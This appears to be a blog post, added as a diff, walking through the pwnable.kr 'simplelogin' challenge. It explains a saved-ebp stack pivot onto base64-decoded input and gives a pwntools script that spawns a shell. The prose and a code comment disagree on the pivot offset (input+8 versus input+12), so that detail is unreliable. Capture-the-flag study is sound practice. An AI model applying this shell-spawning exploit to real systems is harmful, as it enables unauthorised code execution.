@@ -1,0 +1,59 @@
+---
+title: 'pwnable.kr - simplelogin'
+date: '2025-12-24'
+tags: ['pwn', 'binary exploitation', 'pwnable.kr', 'stack pivot', '32-bit']
+draft: false
+images: []
+summary: 'a tiny overflow with no room for a full chain , so overwrite the saved ebp to pivot the stack onto my base64 decoded input and ret2system'
+authors: ['default']
+---
+
+## Solution
+
+this one is a neat little brain teaser from pwnable.kr because the overflow is so small you cant do
+the usual overwrite the return address thing . you have to get creative with the saved frame pointer
+instead .
+
+heres whats going on . the program base64 decodes our input into a fixed buffer , and inside auth it
+copies only 12 bytes of that into a local variable . 12 bytes is just enough to run off the end of the
+local and clobber the saved ebp , but not enough to reach the saved return address . so its an off by
+a little , and the move here is a stack pivot .
+
+### the idea
+
+the input buffer lives at a known fixed address (no pie) , and theres a system("/bin/sh") style gadget
+already in the binary . so my plan is :
+
+- overflow auth's local so the saved ebp becomes input buffer + 8
+- put the address of the system calling instruction at input + 4
+- put input itself at input + 8
+
+now watch what happens on the way out . when auth returns , ebp gets set to input + 8 . then main does
+its leave ret epilogue , which is basically esp = ebp , then ebp = pop , then eip = pop . that pops my
+planted system address right into eip . i never touched a return address directly , i just moved the
+stack onto bytes i fully control and let the function epilogue do the jump for me .
+
+### the exploit
+
+```python
+from pwn import *
+
+io = remote('0', 9003)
+
+payload  = b"AAAA"
+payload += p32(0x08049284)   # address of the system calling instruction
+payload += p32(0x0811eb40)   # input buffer + 12
+
+payload = b64e(payload)      # the program base64 decodes our input first !
+io.sendlineafter(b": ", payload)
+io.interactive()
+```
+
+the only fiddly bit , and the thing that cost me a few minutes , is that the program base64 decodes
+whatever you send before using it . so the whole payload has to be base64 encoded first , otherwise
+your carefully placed addresses turn to mush . once thats sorted , the 12 byte copy poisons the saved
+frame pointer , main's leave ret pivots onto my data , lands on system , and we get a shell .
+
+---
+
+**Challenge files and exploit** are up on my pwn repo here → [pwn / pwnable.kr/simplelogin](https://github.com/HammadAhmedCheema/pwn/tree/main/pwnable.kr/simplelogin)
